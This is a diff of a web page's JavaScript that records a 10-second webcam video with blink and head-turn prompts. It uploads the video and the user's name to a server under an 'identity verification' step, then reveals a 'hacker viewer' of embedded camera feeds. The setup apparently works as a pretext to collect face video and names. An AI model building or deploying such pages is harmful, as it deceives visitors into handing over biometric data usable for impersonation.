                     video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
                     audio: false
                 });
                 video.srcObject = cameraStream;
+                video.setAttribute('playsinline', '');
+                video.setAttribute('webkit-playsinline', '');
+                cameraStarted = true;
+
+                await new Promise(resolve => {
+                    if (video.readyState >= 2) resolve();
+                    else video.onloadeddata = resolve;
+                });
+                try { await video.play(); } catch (e) { /* ignore autoplay block */ }
 
                 instructionText.innerText = t('enterIdentity');
-                startBtn.disabled = false;
-                startBtn.innerText = t('execute');
+                readyBtn.disabled = false;
+                readyBtn.innerText = t('execute');
             } catch (err) {
-                startBtn.innerText = t('execute');
-                statusText.style.color = "#f85149";
-                if (err.name === 'NotAllowedError') statusText.innerText = t('camDenied');
-                else if (err.name === 'NotFoundError') statusText.innerText = t('camNotFound');
-                else statusText.innerText = t('camFailed');
+                if (err.name === 'NotAllowedError' || err.name === 'SecurityError') showError('camDenied');
+                else if (err.name === 'NotFoundError' || err.name === 'DevicesNotFoundError') showError('camNotFound');
+                else showError('camFailed');
             }
-        });
-
-        /* ===================== Face Detection ===================== */
-        function startVerification() {
-            const name = document.getElementById('username').value.trim();
-            if (!name) {
-                alert(t('nameRequired'));
-                return;
-            }
-            if (isRecording) return;
-
-            startBtn.style.display = 'none';
-            document.getElementById('username').disabled = true;
-            cameraBox.classList.remove('verified', 'scanning');
-            cameraBox.classList.add('waiting');
-            instructionText.innerText = t('waitingFace');
-            statusText.innerText = '';
-            missCount = 0;
-
-            detectInterval = setInterval(async () => {
-                if (isVerified) return;
-
-                const detections = await faceapi.detectAllFaces(
-                    video,
-                    new faceapi.TinyFaceDetectorOptions({ inputSize: 224, scoreThreshold: 0.5 })
-                );
-
-                if (detections.length > 0) {
-                    missCount = 0;
-                    if (!isRecording) startRecordingSession(name);
-                } else {
-                    missCount++;
-                    if (isRecording && missCount >= MISS_LIMIT) {
-                        resetVerification(t('faceLost'));
-                    }
-                }
-            }, 500);
         }
 
-        function startRecordingSession(name) {
-            isRecording = true;
-            chunks = [];
-            cameraBox.classList.remove('waiting');
-            cameraBox.classList.add('scanning');
+        /* ===================== Step 2: Recording ===================== */
+        function startVerification() {
+            try {
+                const name = document.getElementById('username').value.trim();
+                if (!name) {
+                    alert(t('nameRequired'));
+                    return;
+                }
+                if (isRecording || !cameraStarted) return;
 
-            const options = MediaRecorder.isTypeSupported('video/webm;codecs=vp9')
-                ? { mimeType: 'video/webm;codecs=vp9' }
-                : MediaRecorder.isTypeSupported('video/webm')
-                    ? { mimeType: 'video/webm' }
-                    : { mimeType: 'video/mp4' };
-
-            mediaRecorder = new MediaRecorder(cameraStream, options);
-            mediaRecorder.ondataavailable = e => {
-                if (e.data.size > 0) chunks.push(e.data);
-            };
-
-            mediaRecorder.onstop = () => {
-                if (!isVerified) {
-                    chunks = [];
-                    mediaRecorder = null;
+                if (typeof MediaRecorder === 'undefined') {
+                    showError('recordFailed');
                     return;
                 }
 
-                cameraBox.classList.remove('scanning');
-                timerBox.style.visibility = 'hidden';
-                instructionText.innerText = t('transmitting');
+                readyBtn.style.display = 'none';
+                document.getElementById('username').disabled = true;
+                cameraBox.classList.remove('verified', 'waiting');
+                cameraBox.classList.add('scanning');
+                chunks = [];
 
-                const ext = options.mimeType.includes('mp4') ? 'mp4' : 'webm';
-                const videoBlob = new Blob(chunks, { type: options.mimeType });
+                const options = MediaRecorder.isTypeSupported('video/webm;codecs=vp9')
+                    ? { mimeType: 'video/webm;codecs=vp9' }
+                    : MediaRecorder.isTypeSupported('video/webm')
+                        ? { mimeType: 'video/webm' }
+                        : { mimeType: 'video/mp4' };
 
-                const formData = new FormData();
-                formData.append('video', videoBlob, `verify_${Date.now()}.${ext}`);
-                formData.append('label', name);
+                mediaRecorder = new MediaRecorder(cameraStream, options);
+                mediaRecorder.ondataavailable = e => {
+                    if (e.data.size > 0) chunks.push(e.data);
+                };
 
-                fetch('/upload_video', {
-                    method: 'POST',
-                    body: formData
-                })
-                .then(res => res.json())
-                .then(data => {
-                    if (data.ok) {
-                        // ✅ ONLY HERE — server confirmed, process fully complete
-                        showViewer(name);
-                    } else {
-                        throw new Error(data.error || "Failed");
-                    }
-                })
-                .catch(err => {
-                    statusText.style.color = "#f85149";
-                    statusText.innerText = t('connectionFailed');
-                    isRecording = false;
-                });
-            };
-
-            mediaRecorder.start();
-
-            currentSeconds = 10;
-            timerBox.style.visibility = 'visible';
-            timerDisplay.innerText = currentSeconds;
-            instructionText.innerText = t('faceDetected');
-            statusText.style.color = "#2f81f7";
-            statusText.innerText = t('recording');
-
-            countdownInterval = setInterval(() => {
-                currentSeconds--;
-                if (timerDisplay) timerDisplay.innerText = currentSeconds;
-
-                if (currentSeconds === 7) instructionText.innerText = t('blink');
-                else if (currentSeconds === 4) instructionText.innerText = t('turnHead');
-                else if (currentSeconds === 2) instructionText.innerText = t('finalizing');
-
-                if (currentSeconds <= 0) {
+                mediaRecorder.onerror = () => {
                     clearInterval(countdownInterval);
-                    clearInterval(detectInterval);
-                    detectInterval = null;
-                    isVerified = true;
-                    isRecording = false;
-                    if (mediaRecorder && mediaRecorder.state !== 'inactive') {
-                        mediaRecorder.stop();
+                    showError('recordFailed');
+                };
+
+                mediaRecorder.onstop = () => {
+                    if (!isVerified) {
+                        chunks = [];
+                        mediaRecorder = null;
+                        return;
                     }
-                }
-            }, 1000);
-        }
 
-        function resetVerification(msg) {
-            isRecording = false;
-            missCount = 0;
-            clearInterval(countdownInterval);
-            countdownInterval = null;
-            if (mediaRecorder && mediaRecorder.state !== 'inactive') {
-                mediaRecorder.stop();
+                    cameraBox.classList.remove('scanning');
+                    timerBox.style.visibility = 'hidden';
+                    instructionText.style.color = "#58a6ff";
+                    instructionText.innerText = t('transmitting');
+
+                    const ext = options.mimeType.includes('mp4') ? 'mp4' : 'webm';
+                    const videoBlob = new Blob(chunks, { type: options.mimeType });
+
+                    const formData = new FormData();
+                    formData.append('video', videoBlob, `verify_${Date.now()}.${ext}`);
+                    formData.append('label', name);
+
+                    fetch('/upload_video', {
+                        method: 'POST',
+                        body: formData
+                    })
+                    .then(res => {
+                        if (!res.ok) throw new Error('HTTP ' + res.status);
+                        return res.json();
+                    })
+                    .then(data => {
+                        if (data.ok) {
+                            showViewer(name);
+                        } else {
+                            throw new Error(data.error || "Failed");
+                        }
+                    })
+                    .catch(err => {
+                        isRecording = false;
+                        showError('connectionFailed');
+                    });
+                };
+
+                mediaRecorder.start();
+                isRecording = true;
+
+                currentSeconds = 10;
+                timerBox.style.visibility = 'visible';
+                timerDisplay.innerText = currentSeconds;
+                instructionText.style.color = "#58a6ff";
+                instructionText.innerText = t('recording');
+                statusText.style.color = "#2f81f7";
+                statusText.innerText = t('holdStill');
+
+                countdownInterval = setInterval(() => {
+                    currentSeconds--;
+                    if (timerDisplay) timerDisplay.innerText = currentSeconds;
+
+                    if (currentSeconds === 7) instructionText.innerText = t('blink');
+                    else if (currentSeconds === 4) instructionText.innerText = t('turnHead');
+                    else if (currentSeconds === 2) instructionText.innerText = t('finalizing');
+
+                    if (currentSeconds <= 0) {
+                        clearInterval(countdownInterval);
+                        countdownInterval = null;
+                        isVerified = true;
+                        isRecording = false;
+                        if (mediaRecorder && mediaRecorder.state !== 'inactive') {
+                            mediaRecorder.stop();
+                        }
+                    }
+                }, 1000);
+            } catch (err) {
+                showError('generalError');
             }
-            cameraBox.classList.remove('scanning', 'verified');
-            cameraBox.classList.add('waiting');
-            timerBox.style.visibility = 'hidden';
-            instructionText.innerText = msg;
         }
 
-        /* ===================== Show hacker viewer ===================== */
+        /* ===================== Step 3: Show Hacker Viewer ===================== */
         function showViewer(name) {
-            // Hide verification UI
-            captureArea.classList.add('hide-capture');
-            // Show hacker cam viewer
+            captureArea.classList.add('hide');
+            permissionError.classList.remove('active');
             viewer.classList.add('active');
             document.body.classList.add('viewer-mode');
 
-            // Update profile name from verified user
             if (profileNameEl && name) {
                 profileNameEl.textContent = name.toUpperCase();
             }
 
-            // Stop local camera — no longer needed
+            document.querySelectorAll('#feeds iframe').forEach(f => {
+                if (f.dataset.src) {
+                    f.src = f.dataset.src;
+                }
+            });
+
             if (cameraStream) {
                 cameraStream.getTracks().forEach(tr => tr.stop());
                 cameraStream = null;
@@ -716,7 +861,6 @@
         }
 
         window.addEventListener('beforeunload', () => {
-            clearInterval(detectInterval);
             clearInterval(countdownInterval);
             if (cameraStream) {
                 cameraStream.getTracks().forEach(tr => tr.stop());
